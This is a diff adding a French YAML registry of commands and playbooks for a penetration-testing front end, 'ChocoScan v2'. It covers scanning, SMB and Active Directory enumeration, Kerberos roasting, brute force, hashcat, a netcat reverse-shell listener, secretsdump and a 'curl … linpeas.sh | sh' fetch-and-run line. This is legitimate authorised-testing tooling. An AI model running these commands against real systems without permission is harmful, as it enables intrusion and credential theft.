@@ -1,0 +1,666 @@
+# ─────────────────────────────────────────────────────────────────────────────
+# ChocoScan v2 — registre des outils
+#
+# Ajouter un outil = ajouter une entrée ici, aucun code à écrire.
+#
+#   id          identifiant unique
+#   name        nom affiché sur le bouton
+#   phase       recon | enum | exploits | access | post
+#   needs       binaire requis (vérifié avec `which`)
+#   cmd         commande, découpée comme un shell (shlex) PUIS remplie :
+#               chaque {variable} reste UN SEUL argument, pas d'injection possible.
+#   parser      (optionnel) nmap | ffuf | searchsploit -> alimente le workspace
+#   root        (optionnel) true si l'outil a besoin des droits root
+#   help        une ligne d'explication
+#   highlight   (optionnel) regex des lignes importantes, surlignées dans la console
+#
+# Variables disponibles :
+#   {target}  cible du workspace        {url}     une URL découverte
+#   {domain}  domaine (ex: box.htb)     {query}   texte libre (searchsploit)
+#   {user} {password}                   {lhost} {lport} {http_port}
+#   {wordlist_dirs} {wordlist_vhosts} {wordlist_users} {wordlist_passwords}
+#   {out}     chemin de sortie du job (fourni automatiquement)
+#   {peas_dir} dossier où tu ranges linpeas.sh / winPEAS.exe
+#
+# Les playbooks (en bas de ce bloc) enchaînent plusieurs outils en un clic.
+# ─────────────────────────────────────────────────────────────────────────────
+
+defaults:
+  wordlist_dirs: /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+  wordlist_vhosts: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+  wordlist_users: /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+  wordlist_passwords: /usr/share/wordlists/rockyou.txt
+  lport: "4444"
+  http_port: "8000"
+  peas_dir: ~/tools/peas
+  user: ""
+  password: ""
+  community: public
+
+# ── Playbooks : une phase entière en un clic ─────────────────────────────────
+# Étapes enchaînées dans l'ordre. for_each: url | service, when: domain | user,
+# when_port: [445, 139]. Les outils non installés sont sautés.
+playbooks:
+  - id: recon-complete
+    name: Recon complète
+    phase: recon
+    help: Nmap, puis WhatWeb et ffuf sur chaque URL HTTP trouvée, vhosts si un domaine est défini, puis searchsploit sur les versions.
+    steps:
+      - tool: nmap-quick
+      - tool: whatweb
+        for_each: url
+      - tool: ffuf-dirs
+        for_each: url
+      - tool: ffuf-vhosts
+        for_each: url
+        when: domain
+        max: 2
+      - tool: searchsploit
+        for_each: service
+
+  - id: recon-approfondie
+    name: Recon approfondie
+    phase: recon
+    help: Tous les ports TCP, puis les scripts vuln de nmap. Plus long, à lancer en parallèle de la recon complète.
+    steps:
+      - tool: nmap-full
+      - tool: nmap-vuln
+
+  - id: enum-smb-ad
+    name: Énumération SMB / AD
+    phase: enum
+    help: Partages anonymes, NetExec, enum4linux-ng et LDAP, seulement si les ports correspondants sont ouverts.
+    steps:
+      - tool: smb-null
+        when_port: [139, 445]
+      - tool: nxc-smb
+        when_port: [445]
+      - tool: nxc-users
+        when_port: [445]
+      - tool: enum4linux
+        when_port: [139, 445]
+      - tool: ldap-base
+        when_port: [389, 636, 3268]
+      - tool: showmount
+        when_port: [2049]
+      - tool: snmpwalk
+        when_port: [161]
+
+  - id: active-directory
+    name: Active Directory
+    phase: enum
+    help: Sans compte - rpcclient, kerbrute et AS-REP roasting. Avec un identifiant de l'onglet Identifiants - BloodHound, Kerberoasting, Certipy et ldapdomaindump. Seulement si les ports AD sont ouverts.
+    steps:
+      - tool: rpcclient
+        when_port: [445, 139]
+        options: [users]
+      - tool: rpcclient
+        when_port: [445, 139]
+        options: [dispinfo]
+      - tool: kerbrute-users
+        when: domain
+        when_port: [88]
+      - tool: asrep-roast
+        when: domain
+        when_port: [88]
+      - tool: bloodhound
+        when: [domain, user]
+        when_port: [389, 636, 3268]
+      - tool: kerberoast
+        when: [domain, user]
+        when_port: [88]
+      - tool: certipy-find
+        when: [domain, user]
+        when_port: [389, 636]
+      - tool: ldapdomaindump
+        when: [domain, user]
+        when_port: [389]
+
+  - id: reuse-creds
+    name: Réutiliser les identifiants
+    phase: access
+    help: Teste l'identifiant (valide, sinon pas encore testé) de l'onglet Identifiants sur chaque service ouvert - SMB, WinRM, LDAP, MSSQL, RDP, SSH, FTP.
+    parallel: 4
+    steps:
+      - {tool: nxc-auth, when: user, when_port: [445], options: [smb]}
+      - {tool: nxc-auth, when: user, when_port: [5985, 5986], options: [winrm]}
+      - {tool: nxc-auth, when: user, when_port: [389, 636], options: [ldap]}
+      - {tool: nxc-auth, when: user, when_port: [1433], options: [mssql]}
+      - {tool: nxc-auth, when: user, when_port: [3389], options: [rdp]}
+      - {tool: nxc-auth, when: user, when_port: [22], options: [ssh]}
+      - {tool: nxc-auth, when: user, when_port: [21], options: [ftp]}
+
+  - id: exploits-auto
+    name: Chercher des exploits
+    phase: exploits
+    help: Searchsploit sur chaque version détectée, puis les scripts vuln de nmap.
+    steps:
+      - tool: searchsploit
+        for_each: service
+        max: 20
+      - tool: nmap-vuln
+
+phases:
+  recon: Recon
+  enum: Énumération
+  exploits: Recherche d'exploits
+  access: Accès initial
+  post: Post-exploitation
+
+tools:
+  # ── Recon ──────────────────────────────────────────────────────────────────
+  - id: nmap-quick
+    name: Nmap rapide
+    phase: recon
+    needs: nmap
+    cmd: nmap {options} {mode} -oX {out}.xml {target}
+    parser: nmap
+    help: Top 1000 ports, scripts par défaut et versions. Remplit les services du workspace.
+    options:
+      - {id: sc, label: "Scripts par défaut (-sC)", args: "-sC", default: true}
+      - {id: sv, label: "Versions des services (-sV)", args: "-sV", default: true}
+      - {id: os, label: "Détection de l'OS (-O)", args: "-O", root: true}
+      - {id: pn, label: "Sans ping (-Pn), si l'hôte ignore l'ICMP", args: "-Pn"}
+      - {id: top100, label: "Top 100 ports seulement", args: "--top-ports 100", group: ports}
+      - {id: allports, label: "Les 65535 ports (-p-)", args: "-p-", group: ports}
+      - {id: open, label: "Afficher seulement les ports ouverts (--open)", args: "--open"}
+      - {id: reason, label: "Raison de chaque état (--reason)", args: "--reason"}
+    modes:
+      ctf: "-T4"
+      reel: "-T3 --max-rate 100 --max-retries 2"
+    highlight:
+      - '/(tcp|udp)\s+open'
+      - 'VULNERABLE'
+      - 'redirect to'
+      - 'Anonymous .* allowed'
+      - 'OS details'
+
+  - id: nmap-full
+    name: Nmap tous les ports
+    phase: recon
+    needs: nmap
+    cmd: nmap -p- {options} {mode} -oX {out}.xml {target}
+    options:
+      - {id: sc, label: "Scripts par défaut (-sC)", args: "-sC"}
+      - {id: sv, label: "Versions des services (-sV)", args: "-sV", default: true}
+      - {id: os, label: "Détection de l'OS (-O)", args: "-O", root: true}
+      - {id: pn, label: "Sans ping (-Pn)", args: "-Pn"}
+      - {id: open, label: "Afficher seulement les ports ouverts (--open)", args: "--open", default: true}
+      - {id: reason, label: "Raison de chaque état (--reason)", args: "--reason"}
+    modes:
+      ctf: "-T4 --min-rate 2000"
+      reel: "-T3 --max-rate 100 --max-retries 2"
+    parser: nmap
+    help: Les 65535 ports TCP. Plus long, mais trouve les services cachés.
+    highlight:
+      - '/(tcp|udp)\s+open'
+
+  - id: nmap-udp
+    name: Nmap UDP
+    phase: recon
+    needs: nmap
+    root: true
+    cmd: nmap -sU {options} {mode} -oX {out}.xml {target}
+    options:
+      - {id: top20, label: "Top 20 ports UDP", args: "--top-ports 20", group: ports}
+      - {id: top100, label: "Top 100 ports UDP", args: "--top-ports 100", group: ports, default: true}
+      - {id: top1000, label: "Top 1000 ports UDP (long)", args: "--top-ports 1000", group: ports}
+      - {id: common, label: "SNMP, TFTP, NTP, IPMI, IKE, mDNS seulement", args: "-p 69,123,161,500,623,5353", group: ports}
+      - {id: sv, label: "Versions des services (-sV)", args: "-sV", default: true}
+      - {id: fastv, label: "Versions rapides (--version-intensity 0)", args: "--version-intensity 0"}
+      - {id: sc, label: "Scripts par défaut (-sC)", args: "-sC"}
+      - {id: pn, label: "Sans ping (-Pn)", args: "-Pn"}
+      - {id: open, label: "Seulement les ports ouverts (--open)", args: "--open", default: true}
+    modes:
+      ctf: "-T4"
+      reel: "-T3 --max-rate 50"
+    parser: nmap
+    help: SNMP, TFTP, NTP, IKE… Top 100 ports par défaut. Nécessite root.
+    highlight:
+      - '/udp\s+open\b'
+
+  - id: whatweb
+    name: WhatWeb
+    phase: recon
+    needs: whatweb
+    cmd: whatweb {options} {mode} {url}
+    options:
+      - {id: verbose, label: "Détail de chaque plugin (-v)", args: "-v"}
+      - {id: noerr, label: "Masquer les erreurs (--no-errors)", args: "--no-errors"}
+    modes:
+      ctf: "-a 3"
+      reel: "-a 1"
+    help: Identifie la stack web (CMS, framework, serveur).
+
+  - id: ffuf-dirs
+    name: Ffuf répertoires
+    phase: recon
+    needs: ffuf
+    cmd: ffuf -u {url}/FUZZ -w {wordlist_dirs} -ac {options} {mode} -of json -o {out}.json
+    options:
+      - {id: ext, label: "Extensions .php .txt .html (-e)", args: "-e .php,.txt,.html"}
+      - {id: recursion, label: "Récursif, profondeur 2", args: "-recursion -recursion-depth 2"}
+      - {id: follow, label: "Suivre les redirections (-r)", args: "-r"}
+      - {id: mcall, label: "Tous les codes sauf 404 (-mc all -fc 404)", args: "-mc all -fc 404"}
+      - {id: ic, label: "Ignorer les commentaires de la wordlist (-ic)", args: "-ic"}
+      - {id: verbose, label: "URL complète et redirections (-v)", args: "-v"}
+    modes:
+      ctf: "-t 50"
+      reel: "-t 5 -rate 20"
+    parser: ffuf
+    help: Fuzzing de répertoires et fichiers, filtrage automatique (-ac).
+    highlight:
+      - '\[Status: (2\d\d|3\d\d|401|403)'
+
+  - id: ffuf-vhosts
+    name: Ffuf vhosts
+    phase: recon
+    needs: ffuf
+    cmd: 'ffuf -u {url} -H "Host: FUZZ.{domain}" -w {wordlist_vhosts} -ac {options} {mode} -of json -o {out}.json'
+    options:
+      - {id: mcall, label: "Tous les codes sauf 404 (-mc all -fc 404)", args: "-mc all -fc 404"}
+      - {id: follow, label: "Suivre les redirections (-r)", args: "-r"}
+      - {id: ic, label: "Ignorer les commentaires de la wordlist (-ic)", args: "-ic"}
+      - {id: verbose, label: "Détail des réponses (-v)", args: "-v"}
+    modes:
+      ctf: "-t 50"
+      reel: "-t 5 -rate 20"
+    parser: ffuf
+    help: Cherche les virtual hosts cachés (dev., admin., api....). Très courant sur HTB.
+    highlight:
+      - '\[Status: '
+
+  - id: gobuster-dir
+    name: Gobuster dir
+    phase: recon
+    needs: gobuster
+    cmd: gobuster dir -u {url} -w {wordlist_dirs} -q {options} {mode}
+    options:
+      - {id: ext, label: "Extensions php, txt, html (-x)", args: "-x php,txt,html"}
+      - {id: insecure, label: "Ignorer le certificat TLS (-k)", args: "-k"}
+      - {id: follow, label: "Suivre les redirections (-r)", args: "-r"}
+      - {id: expanded, label: "Afficher les URL complètes (-e)", args: "-e"}
+      - {id: noerr, label: "Masquer les erreurs (--no-error)", args: "--no-error"}
+    modes:
+      ctf: "-t 50"
+      reel: "-t 5 --delay 200ms"
+    help: Alternative à ffuf pour les répertoires.
+    highlight:
+      - '\(Status: (2\d\d|3\d\d|401|403)\)'
+
+  - id: feroxbuster
+    name: Feroxbuster
+    phase: recon
+    needs: feroxbuster
+    cmd: feroxbuster -u {url} -w {wordlist_dirs} -q --no-state {options} {mode}
+    options:
+      - {id: ext, label: "Extensions php, txt, html (-x)", args: "-x php,txt,html"}
+      - {id: norecurse, label: "Pas de récursion (-n)", args: "-n", group: depth}
+      - {id: depth2, label: "Récursion limitée à 2 niveaux (-d 2)", args: "-d 2", group: depth}
+      - {id: insecure, label: "Ignorer le certificat TLS (-k)", args: "-k"}
+      - {id: follow, label: "Suivre les redirections (-r)", args: "-r"}
+      - {id: no404, label: "Masquer les 404 (-C 404)", args: "-C 404"}
+    modes:
+      ctf: "-t 50"
+      reel: "-t 5 --rate-limit 20"
+    help: Fuzzing récursif de répertoires.
+    highlight:
+      - '^(200|301|302|401|403)\s'
+
+  - id: nikto
+    name: Nikto
+    phase: recon
+    needs: nikto
+    cmd: nikto -h {url} {options} {mode}
+    help: Scanner de vulnérabilités web classiques. Très bruyant.
+    noisy: true
+    options:
+      - {id: nointeractive, label: "Sans questions interactives (-nointeractive)", args: "-nointeractive", default: true}
+      - {id: nodos, label: "Exclure les tests de déni de service (-Tuning x6)", args: "-Tuning x6", default: true}
+      - {id: ssl, label: "Forcer HTTPS (-ssl)", args: "-ssl"}
+      - {id: maxtime, label: "Arrêter après 10 minutes (-maxtime 10m)", args: "-maxtime 10m"}
+    modes:
+      reel: "-Pause 1"
+
+  # ── Énumération ────────────────────────────────────────────────────────────
+  - id: smb-null
+    name: SMB partages (anonyme)
+    phase: enum
+    needs: smbclient
+    cmd: smbclient -N -L //{target} {options}
+    help: Liste les partages SMB sans identifiants.
+    options:
+      - {id: nt1, label: "Autoriser SMBv1, vieilles box (client min protocol=NT1)", args: "'--option=client min protocol=NT1'"}
+      - {id: grep, label: "Sortie compacte (-g)", args: "-g"}
+    highlight:
+      - 'Disk'
+      - 'IPC'
+
+  - id: nxc-smb
+    name: NetExec SMB
+    phase: enum
+    needs: nxc
+    cmd: nxc smb {target} -u {user} -p {password} {options}
+    options:
+      - {id: shares, label: "Partages et droits (--shares)", args: "--shares", default: true}
+      - {id: passpol, label: "Politique de mots de passe (--pass-pol)", args: "--pass-pol"}
+      - {id: sessions, label: "Sessions actives (--sessions)", args: "--sessions"}
+      - {id: loggedon, label: "Utilisateurs connectés (--loggedon-users)", args: "--loggedon-users"}
+      - {id: spider, label: "Lister les fichiers des partages (-M spider_plus)", args: "-M spider_plus"}
+      - {id: local, label: "Compte local, pas de domaine (--local-auth)", args: "--local-auth"}
+    help: Partages accessibles avec (ou sans) identifiants. Laisse user/password vides pour une session nulle.
+    highlight:
+      - '\[\+\]'
+      - 'READ'
+      - 'WRITE'
+
+  - id: nxc-users
+    name: NetExec utilisateurs
+    phase: enum
+    needs: nxc
+    cmd: nxc smb {target} -u {user} -p {password} --users {options}
+    parser: users
+    options:
+      - {id: rid, label: "RID brute (--rid-brute)", args: "--rid-brute", default: true}
+      - {id: pol, label: "Politique de mots de passe (--pass-pol)", args: "--pass-pol"}
+      - {id: groups, label: "Groupes (--groups)", args: "--groups"}
+      - {id: local, label: "Compte local, pas de domaine (--local-auth)", args: "--local-auth"}
+    help: Énumère les comptes (RID brute).
+    highlight:
+      - 'SidTypeUser'
+      - '\[\+\]'
+
+  - id: enum4linux
+    name: enum4linux-ng
+    phase: enum
+    needs: enum4linux-ng
+    cmd: enum4linux-ng {options} {target}
+    parser: users
+    options:
+      - {id: all, label: "Tout (-A)", args: "-A", group: scope, default: true}
+      - {id: simple, label: "Tout, version rapide (-As)", args: "-As", group: scope}
+      - {id: rid, label: "RID cycling en plus (-R)", args: "-R"}
+      - {id: detail, label: "Détails des utilisateurs et groupes (-d)", args: "-d"}
+    help: Énumération SMB/RPC complète.
+    highlight:
+      - '\[\+\]'
+      - 'username:'
+      - 'Domain:'
+
+  - id: ldap-base
+    name: LDAP contextes
+    phase: enum
+    needs: ldapsearch
+    cmd: ldapsearch -x -H ldap://{target} {options} -s base namingcontexts
+    options:
+      - {id: lll, label: "Sortie compacte (-LLL)", args: "-LLL", default: true}
+      - {id: starttls, label: "Chiffrer avec StartTLS (-ZZ)", args: "-ZZ"}
+    help: Récupère le nom de domaine AD via LDAP anonyme.
+
+  - id: showmount
+    name: NFS exports
+    phase: enum
+    needs: showmount
+    cmd: showmount {options} {target}
+    options:
+      - {id: exports, label: "Partages exportés (-e)", args: "-e", group: what, default: true}
+      - {id: all, label: "Clients et dossiers montés (-a)", args: "-a", group: what}
+      - {id: dirs, label: "Dossiers montés seulement (-d)", args: "-d", group: what}
+    help: Liste les partages NFS exportés.
+
+  - id: snmpwalk
+    name: SNMP walk
+    phase: enum
+    needs: snmpwalk
+    cmd: snmpwalk {options} -c {community} {target}
+    help: Lit la MIB SNMP avec la communauté indiquée ("public" par défaut).
+    options:
+      - {id: v2c, label: "SNMP v2c", args: "-v2c", group: version, default: true}
+      - {id: v1, label: "SNMP v1", args: "-v1", group: version}
+      - {id: fast, label: "Délai court, 1 seul essai (-t 2 -r 1)", args: "-t 2 -r 1"}
+      - {id: values, label: "Valeurs seulement (-Oqv)", args: "-Oqv"}
+
+  # ── Active Directory ───────────────────────────────────────────────────────
+  - id: rpcclient
+    name: rpcclient (session nulle)
+    phase: enum
+    needs: rpcclient
+    cmd: rpcclient -U '' -N {target} {options}
+    parser: users
+    help: Interroge le RPC Windows sans identifiants. Choisis la requête.
+    options:
+      - {id: users, label: "Utilisateurs du domaine (enumdomusers)", args: "-c enumdomusers", group: cmd, default: true}
+      - {id: groups, label: "Groupes du domaine (enumdomgroups)", args: "-c enumdomgroups", group: cmd}
+      - {id: dispinfo, label: "Utilisateurs avec descriptions (querydispinfo)", args: "-c querydispinfo", group: cmd}
+      - {id: srvinfo, label: "Infos serveur (srvinfo)", args: "-c srvinfo", group: cmd}
+    highlight:
+      - 'user:\[.*\] rid'
+      - 'Desc:'
+
+  - id: kerbrute-users
+    name: Kerbrute userenum
+    phase: enum
+    needs: kerbrute
+    cmd: kerbrute userenum -d {domain} --dc {target} {options} {mode} {wordlist_users}
+    parser: users
+    help: Trouve les comptes valides via Kerberos (port 88), sans identifiants et sans verrouiller de compte.
+    options:
+      - {id: downgrade, label: "Forcer RC4, hash AS-REP plus facile à casser (--downgrade)", args: "--downgrade"}
+      - {id: verbose, label: "Afficher aussi les échecs (-v)", args: "-v"}
+    modes:
+      ctf: "-t 50"
+      reel: "--delay 300"
+    highlight:
+      - 'VALID USERNAME'
+      - 'NOT PREAUTH'
+
+  - id: asrep-roast
+    name: AS-REP roasting
+    phase: enum
+    needs: impacket-GetNPUsers
+    cmd: impacket-GetNPUsers {domain}/ -usersfile {wordlist_users} -dc-ip {target} -no-pass {options} -outputfile {out}.hashes
+    parser: hashes
+    help: Comptes sans pré-authentification Kerberos, sans identifiants. Mets dans la liste les utilisateurs trouvés (kerbrute, rpcclient). Hashes dans le dossier du job, à casser avec hashcat -m 18200.
+    options:
+      - {id: hashcat, label: "Format hashcat", args: "-format hashcat", group: fmt, default: true}
+      - {id: john, label: "Format john", args: "-format john", group: fmt}
+    highlight:
+      - '\$krb5asrep\$'
+
+  - id: kerberoast
+    name: Kerberoasting
+    phase: enum
+    needs: impacket-GetUserSPNs
+    cmd: impacket-GetUserSPNs {domain}/{user}:{password} -dc-ip {target} {options} -outputfile {out}.hashes
+    parser: hashes
+    help: Comptes de service (SPN) et leurs tickets TGS, avec un compte du domaine. À casser avec hashcat -m 13100.
+    options:
+      - {id: request, label: "Demander les tickets (-request)", args: "-request", default: true}
+      - {id: stealth, label: "Sans le filtre LDAP servicePrincipalName=* (-stealth)", args: "-stealth"}
+    highlight:
+      - '\$krb5tgs\$'
+      - 'ServicePrincipalName'
+
+  - id: bloodhound
+    name: BloodHound (collecte CE)
+    phase: enum
+    needs: bloodhound-ce-python
+    cmd: bloodhound-ce-python -d {domain} -u {user} -p {password} -ns {target} {options} --zip
+    help: Collecte l'AD pour BloodHound CE avec un compte du domaine. Le zip est dans le dossier du job, à importer dans BloodHound.
+    options:
+      - {id: all, label: "Tout (-c All)", args: "-c All", group: coll, default: true}
+      - {id: default, label: "Collecte par défaut (-c Default)", args: "-c Default", group: coll}
+      - {id: dconly, label: "DC seulement, discret (-c DCOnly)", args: "-c DCOnly", group: coll}
+      - {id: dnstcp, label: "DNS en TCP, via un tunnel (--dns-tcp)", args: "--dns-tcp"}
+    highlight:
+      - 'Found \d+'
+      - 'Compressing'
+      - 'ERROR'
+
+  - id: certipy-find
+    name: Certipy (ADCS)
+    phase: enum
+    needs: certipy-ad
+    cmd: certipy-ad find -u {user}@{domain} -p {password} -dc-ip {target} -stdout {options}
+    help: Cherche les modèles de certificats vulnérables (ESC1 à ESC16) avec un compte du domaine.
+    options:
+      - {id: vulnerable, label: "Seulement les modèles vulnérables (-vulnerable)", args: "-vulnerable", default: true}
+      - {id: enabled, label: "Seulement les modèles activés (-enabled)", args: "-enabled"}
+      - {id: hideadmins, label: "Masquer les droits admin (-hide-admins)", args: "-hide-admins"}
+    highlight:
+      - 'ESC\d+'
+      - '\[!\] Vulnerabilities'
+
+  - id: ldapdomaindump
+    name: ldapdomaindump
+    phase: enum
+    needs: ldapdomaindump
+    cmd: 'ldapdomaindump -u "{domain}\\{user}" -p {password} {options} ldap://{target}'
+    help: Exporte utilisateurs, groupes, ordinateurs et politiques en HTML (dossier du job).
+    options:
+      - {id: htmlonly, label: "HTML seulement (--no-json --no-grep)", args: "--no-json --no-grep"}
+    highlight:
+      - '\[\+\]'
+
+  # ── Recherche d'exploits ───────────────────────────────────────────────────
+  - id: searchsploit
+    name: Searchsploit
+    phase: exploits
+    needs: searchsploit
+    cmd: searchsploit -j {options} {query}
+    options:
+      - {id: title, label: "Chercher dans le titre seulement (-t)", args: "-t"}
+      - {id: exact, label: "Correspondance exacte (-e)", args: "-e"}
+      - {id: strict, label: "Version stricte, pas de plage (-s)", args: "-s"}
+    parser: searchsploit
+    help: Cherche dans Exploit-DB. Le playbook « Chercher des exploits » le lance sur chaque version détectée.
+
+  - id: nmap-vuln
+    name: Nmap scripts vuln
+    phase: exploits
+    needs: nmap
+    cmd: nmap -sV {options} {mode} -oX {out}.xml {target}
+    parser: nmap
+    help: Scripts NSE de la catégorie vuln. Bruyant, et certains scripts sont intrusifs.
+    noisy: true
+    options:
+      - {id: vuln, label: "Tous les scripts vuln (--script vuln)", args: "--script vuln", group: scripts, default: true}
+      - {id: safe, label: "Seulement les scripts vuln non intrusifs", args: "'--script=vuln and safe'", group: scripts}
+      - {id: vulners, label: "Base vulners, sans attaquer (--script vulners)", args: "--script vulners", group: scripts}
+      - {id: allports, label: "Les 65535 ports (-p-)", args: "-p-"}
+      - {id: pn, label: "Sans ping (-Pn)", args: "-Pn"}
+      - {id: open, label: "Seulement les ports ouverts (--open)", args: "--open", default: true}
+    modes:
+      ctf: "-T4"
+      reel: "-T3 --max-rate 50"
+    highlight:
+      - 'VULNERABLE'
+      - 'CVE-\d{4}-\d+'
+      - 'State: (LIKELY )?VULNERABLE'
+
+  # ── Accès initial ──────────────────────────────────────────────────────────
+  - id: listener
+    name: Listener netcat
+    phase: access
+    needs: nc
+    cmd: nc -lvnp {lport}
+    help: Attend un reverse shell. Tu peux taper des commandes dans la console du job.
+    highlight:
+      - 'Connection received'
+      - 'connect to'
+
+  - id: hydra-ssh
+    name: Hydra SSH
+    phase: access
+    needs: hydra
+    cmd: hydra -l {user} -P {wordlist_passwords} {options} {mode} ssh://{target}
+    noisy: true
+    options:
+      - {id: nsr, label: "Tester aussi vide, login et login inversé (-e nsr)", args: "-e nsr"}
+      - {id: first, label: "S'arrêter au premier trouvé (-f)", args: "-f", default: true}
+      - {id: norestore, label: "Ignorer une session interrompue (-I)", args: "-I", default: true}
+      - {id: verbose, label: "Afficher chaque essai (-V)", args: "-V"}
+    modes:
+      ctf: "-t 4"
+      reel: "-t 1 -W 5"
+    help: Brute force SSH sur un utilisateur. Seulement sur une cible autorisée.
+    highlight:
+      - 'login:\s+\S+\s+password:'
+
+  - id: nxc-auth
+    name: NetExec (tester un identifiant)
+    phase: access
+    needs: nxc
+    cmd: nxc {options} {target} -u {user} -p {password}
+    help: Teste un identifiant sur un protocole. « Pwn3d! » = admin sur la machine.
+    options:
+      - {id: smb, label: "SMB (445)", args: "smb", group: proto}
+      - {id: winrm, label: "WinRM (5985)", args: "winrm", group: proto, default: true}
+      - {id: ldap, label: "LDAP (389)", args: "ldap", group: proto}
+      - {id: mssql, label: "MSSQL (1433)", args: "mssql", group: proto}
+      - {id: rdp, label: "RDP (3389)", args: "rdp", group: proto}
+      - {id: ssh, label: "SSH (22)", args: "ssh", group: proto}
+      - {id: ftp, label: "FTP (21)", args: "ftp", group: proto}
+      - {id: local, label: "Compte local (--local-auth, SMB/WinRM/MSSQL)", args: "--local-auth"}
+      - {id: continue, label: "Continuer après un succès (--continue-on-success)", args: "--continue-on-success"}
+    highlight:
+      - '\[\+\]'
+      - 'Pwn3d!'
+
+  - id: hashcat
+    name: Hashcat
+    phase: access
+    needs: hashcat
+    cmd: hashcat -m {hash_mode} {hashfile} {wordlist_passwords} {options} -o {out}.cracked --outfile-format 1,2 --potfile-disable
+    parser: hashcat
+    help: Casse un fichier de hashes. Le plus simple - bouton « Casser » dans l'onglet Identifiants (mode détecté, mot de passe ajouté tout seul).
+    options:
+      - {id: opt, label: "Noyaux optimisés, plus rapide (-O)", args: "-O", default: true}
+      - {id: best64, label: "Règles best64 (variantes : Password1, p@ssword…)", args: "-r /usr/share/hashcat/rules/best64.rule"}
+      - {id: force, label: "Forcer, VM sans GPU (--force)", args: "--force"}
+      - {id: workload, label: "Charge maximale (-w 3)", args: "-w 3"}
+    highlight:
+      - 'Status\.+: Cracked'
+      - 'Recovered\.+: [1-9]'
+
+  - id: evil-winrm
+    name: Evil-WinRM
+    phase: access
+    needs: evil-winrm
+    cmd: evil-winrm -i {target} -u {user} -p {password} {options}
+    help: Shell PowerShell via WinRM (5985/5986). Tape tes commandes dans la console du job.
+    options:
+      - {id: ssl, label: "WinRM en HTTPS, port 5986 (-S)", args: "-S"}
+    highlight:
+      - 'Evil-WinRM shell'
+      - 'PS .*>'
+
+  # ── Post-exploitation ──────────────────────────────────────────────────────
+  - id: serve-peas
+    name: Servir linpeas/winpeas
+    phase: post
+    needs: python3
+    cmd: python3 -m http.server {http_port} -d {peas_dir}
+    help: "Sur la cible : curl http://LHOST:PORT/linpeas.sh | sh > /tmp/lp.txt"
+
+  - id: chocoprivesc
+    name: Analyser avec ChocoPrivesc
+    phase: post
+    needs: chocoprivesc
+    cmd: chocoprivesc -f {peas_file} --verbose
+    help: Corrèle une sortie linpeas/winpeas avec GTFOBins et LOLBAS.
+
+  - id: secretsdump
+    name: secretsdump
+    phase: post
+    needs: impacket-secretsdump
+    cmd: impacket-secretsdump {options} {domain}/{user}:{password}@{target}
+    parser: secretsdump
+    help: Extrait les hashes (SAM, LSA, NTDS) avec un compte admin. Les hashes NTLM s'ajoutent ensuite dans Identifiants.
+    noisy: true
+    options:
+      - {id: ntlm, label: "NTDS, hashes NTLM seulement (-just-dc-ntlm)", args: "-just-dc-ntlm", group: scope}
+      - {id: dc, label: "NTDS complet (-just-dc)", args: "-just-dc", group: scope}
+    highlight:
+      - ':::$'
+      - 'Administrator'
